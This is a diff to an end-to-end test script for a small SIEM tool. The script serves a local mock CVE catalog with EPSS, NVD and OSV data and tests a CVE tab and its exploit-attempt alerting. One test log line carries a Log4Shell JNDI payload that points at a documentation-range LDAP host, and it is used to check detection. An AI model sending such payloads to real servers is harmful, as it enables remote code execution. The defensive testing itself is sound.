@@ -35,13 +35,49 @@ def free_port():
         return s.getsockname()[1]
 
 
+def cve_fixtures(workdir):
+    """Serve a small CVE catalog, EPSS scores and NVD/OSV records, so no test reaches the real network."""
+    import gzip, http.server, json as _json, threading
+    d = os.path.join(workdir, "cve")
+    os.makedirs(os.path.join(d, "osv"))
+    vulns = [{"cveID": i, "vendorProject": v, "product": p, "vulnerabilityName": n, "shortDescription": n + ".",
+              "requiredAction": "Apply updates per vendor instructions.", "dateAdded": "2021-12-10", "dueDate": "2021-12-24",
+              "knownRansomwareCampaignUse": r, "cwes": ["CWE-20"]} for i, v, p, n, r in [
+        ("CVE-2021-44228", "Apache", "Log4j2", "Apache Log4j2 Remote Code Execution Vulnerability", "Known"),
+        ("CVE-2017-9841", "PHPUnit", "PHPUnit", "PHPUnit Command Injection Vulnerability", "Unknown"),
+        ("CVE-2014-6271", "GNU", "Bourne-Again Shell (Bash)", "GNU Bourne-Again Shell (Bash) Arbitrary Code Execution Vulnerability", "Unknown")]]
+    Path(d, "kev.json").write_text(_json.dumps({"catalogVersion": "2026.12.10", "count": 3, "vulnerabilities": vulns}))
+    Path(d, "epss_scores-current.csv.gz").write_bytes(gzip.compress(
+        b"#model_version:v2026.06.15,score_date:2026-12-10T12:00:21Z\ncve,epss,percentile\n"
+        b"CVE-2021-44228,0.99999,1.0\nCVE-2014-6271,0.94,0.998\nCVE-2017-9841,0.0912,0.95\n"))
+    Path(d, "nvd").write_text(_json.dumps({"vulnerabilities": [{"cve": {"id": "CVE-2021-44228", "vulnStatus": "Analyzed", "published": "2021-12-10T10:15:09.143",
+        "descriptions": [{"lang": "en", "value": "Apache Log4j2 JNDI features do not protect against attacker controlled LDAP."}],
+        "metrics": {"cvssMetricV31": [{"source": "nvd@nist.gov", "type": "Primary", "cvssData": {"version": "3.1",
+            "vectorString": "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:C/C:H/I:H/A:H", "baseScore": 10.0, "baseSeverity": "CRITICAL"}}]},
+        "weaknesses": [{"description": [{"lang": "en", "value": "CWE-502"}]}],
+        "references": [{"url": "https://logging.apache.org/log4j/2.x/security.html", "tags": ["Vendor Advisory"]}]}}]}))
+    Path(d, "osv", "CVE-2021-44228").write_text(_json.dumps({"id": "CVE-2021-44228", "details": "Log4j2 JNDI lookups.",
+        "aliases": ["GHSA-jfh8-c2jp-5v3q"], "affected": [{"package": {"ecosystem": "Maven", "name": "org.apache.logging.log4j:log4j-core"},
+        "ranges": [{"events": [{"introduced": "2.0"}, {"fixed": "2.15.0"}]}]}]}))
+
+    class Quiet(http.server.SimpleHTTPRequestHandler):
+        def __init__(self, *a, **k): super().__init__(*a, directory=d, **k)
+        def log_message(self, *a): pass
+    srv = http.server.ThreadingHTTPServer(("127.0.0.1", 0), Quiet)
+    threading.Thread(target=srv.serve_forever, daemon=True).start()
+    return f"http://127.0.0.1:{srv.server_address[1]}"
+
+
 def start(binary, workdir):
+    cve_url = cve_fixtures(workdir)
     port = free_port()
     log = open(os.path.join(workdir, "server.log"), "w+")
     proc = subprocess.Popen([binary, "-addr", f"127.0.0.1:{port}", "-db", os.path.join(workdir, "siemlite.db"), "-local-addr", f"127.0.0.1:{free_port()}"],
                             stdout=log, stderr=subprocess.STDOUT,
                             # IP location data is downloaded from here: nothing listens, so no test reaches the real network
-                            env={**os.environ, "SIEMLITE_GEOIP_DOWNLOAD_URL": "https://127.0.0.1:1/free/"})
+                            env={**os.environ, "SIEMLITE_GEOIP_DOWNLOAD_URL": "https://127.0.0.1:1/free/",
+                                 # the CVE catalog, scores and NVD/OSV records come from cve_fixtures
+                                 "SIEMLITE_CVE_DOWNLOAD_URL": cve_url})
     password = None
     for _ in range(300):
         log.seek(0)
@@ -1143,7 +1179,57 @@ def main(binary, loggen):
             check(True, "a friendly list can be deleted")
             page.click("#itab-cve")
             page.wait_for_selector("#ipane-cve:not([hidden])")
-            check("Coming soon" in page.inner_text("#ipane-cve"), "the CVE tab says it is coming soon")
+            check("/intel/cve" in page.url, "the CVE List tab has its own address")
+            page.locator("#cve-cat-title", has_text="Catalog (3)").wait_for(timeout=20000)
+            ids = page.locator("#cve-all .cve-id").all_inner_texts()
+            check(ids == ["CVE-2021-44228", "CVE-2014-6271", "CVE-2017-9841"], f"the catalog downloads on its own and is ranked by EPSS ({ids})")
+            check(page.is_checked("#cve-on") and "catalog 2026.12.10" in page.inner_text("#cve-status"), "daily downloads are on by default and the status says what was downloaded")
+            first = page.locator("#cve-all .cve-card").first
+            check("EPSS 99.9%" in first.inner_text() and "Used in ransomware" in first.inner_text(), "a card shows the EPSS score and ransomware use")
+            # An attack in the logs shows up as an attempt, with an alert.
+            origin = url.rstrip("/")
+            r = page.request.post(url + "api/v1/logs?source=nginx", headers={"Origin": origin, "Content-Type": "text/plain"},
+                                  data='203.0.113.99 - - [10/Dec/2026:10:00:00 +0000] "GET /?x=${jndi:ldap://203.0.113.99:1389/a} HTTP/1.1" 404 0 "-" "curl"\n')
+            check(r.status in (200, 202), f"an exploit attempt is sent as a log line ({r.status})")
+            seen = page.locator("#cve-seen .cve-card")
+            for _ in range(30):
+                page.click("#itab-feeds"); page.click("#itab-cve")
+                page.locator("#cve-cat-title", has_text="Catalog").wait_for()
+                if seen.count():
+                    break
+                time.sleep(1)
+            check(seen.count() == 1 and "CVE-2021-44228" in seen.first.inner_text() and "Attempted once" in seen.first.inner_text()
+                  and "203.0.113.99" in seen.first.inner_text(), "the attempt is listed under Attempted here, with where it came from")
+            seen.first.get_by_role("button", name="NVD Fetch").click()
+            seen.first.get_by_text("Open in NVD").wait_for()
+            check("CVSS 3.1: 10.0 Critical" in seen.first.inner_text() and "CWE-502" in seen.first.inner_text(), "NVD Fetch shows the CVSS score and weakness")
+            seen.first.get_by_role("button", name="Fetch OSV").click()
+            seen.first.get_by_text("Open in OSV").wait_for()
+            check("fixed in 2.15.0" in seen.first.inner_text() and "GHSA-jfh8-c2jp-5v3q" in seen.first.inner_text(), "Fetch OSV shows the affected packages and other names")
+            bash = page.locator("#cve-all .cve-card", has_text="CVE-2014-6271")
+            bash.get_by_role("button", name="Fetch OSV").click()
+            bash.locator(".cve-err").wait_for()
+            check("OSV has no record" in bash.inner_text(), "a CVE OSV doesn't know says so")
+            errors[:] = [e for e in errors if "status of 404" not in e]  # that lookup's 404 is logged to the console
+            page.click("#itab-feeds"); page.click("#itab-cve")
+            page.locator("#cve-seen .cve-card", has_text="Open in NVD").wait_for()
+            check(True, "fetched details are kept")
+            page.fill("#cve-q", "phpunit")
+            page.locator("#cve-cat-title", has_text="Catalog (1)").wait_for()
+            check(page.locator("#cve-all .cve-id").all_inner_texts() == ["CVE-2017-9841"], "the catalog search finds by product")
+            page.fill("#cve-q", "")
+            page.locator("#cve-seen .cve-card").first.get_by_role("link", name="Search events").click()
+            page.wait_for_selector("tr.ev")
+            check(page.input_value("#q") == "cve=CVE-2021-44228" and page.locator("tr.ev").count() == 1
+                  and "Exploit attempt" in page.locator("tr.ev").first.inner_text(), "Search events finds the attempt, marked Exploit attempt")
+            alert = None
+            for _ in range(30):
+                body = page.request.get(url + "api/v1/alerts?status=open").json()
+                alert = next((a for a in body.get("alerts", []) if a.get("rule_name") == "Exploit attempt on a known exploited vulnerability"), None)
+                if alert:
+                    break
+                time.sleep(1)
+            check(alert is not None and alert.get("group_value") == "203.0.113.99", "the built-in rule raises an alert for the attacking address")
             page.goto(url + "#/integrations")
             page.wait_for_selector("#int-mcp .integ-toggle")
             # Slack and Teams: off until an address is saved; a wrong address is refused with a reason.
